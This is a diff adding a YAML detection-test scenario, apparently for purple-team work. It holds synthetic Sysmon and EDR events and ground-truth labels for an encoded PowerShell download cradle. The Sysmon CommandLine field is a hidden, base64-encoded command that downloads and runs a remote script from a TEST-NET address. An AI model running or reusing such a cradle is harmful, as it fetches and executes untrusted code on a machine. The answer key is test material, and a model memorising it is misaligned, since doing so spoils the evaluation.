@@ -1,0 +1,40 @@
+schema_version: "1.0"
+scenario_id: "art-01-encoded-powershell"
+title: "Atomic Red Team: Encoded PowerShell Download Cradle"
+description: "Synthetic T1059.001 encoded PowerShell execution contacting an external TEST-NET IP."
+category: "atomic_red_team"
+tags:
+  suite: "purple-team"
+events:
+  - id: "ev-1"
+    target: "both"
+    offset_ms: 0
+    source: "WinEventLog:Microsoft-Windows-Sysmon/Operational"
+    sourcetype: "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational"
+    host: "ws-01.corp.example"
+    labels:
+      event_id: "1"
+    payload:
+      EventID: 1
+      Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      CommandLine: "powershell.exe -NoP -NonI -W Hidden -Enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwAxADkAMgAuADAALgAyAC4ANQA1AC8AcABhAHkAbABvAGEAZAAuAHAAcwAxACcAKQA="
+      User: "CONTOSO\\jdoe"
+  - id: "ev-2"
+    target: "loki"
+    offset_ms: 1500
+    source: "edr"
+    labels:
+      severity: "high"
+    payload: "Encoded PowerShell cradle on ws-01.corp.example contacting 192.0.2.55"
+ground_truth:
+  expected_verdict: "malicious"
+  expected_severity: "high"
+  is_true_positive: true
+  mitre_techniques:
+    - "T1059.001"
+  expected_entities:
+    - kind: "host"
+      value: "ws-01.corp.example"
+    - kind: "ip"
+      value: "192.0.2.55"
+  notes: "True positive encoded PowerShell cradle"
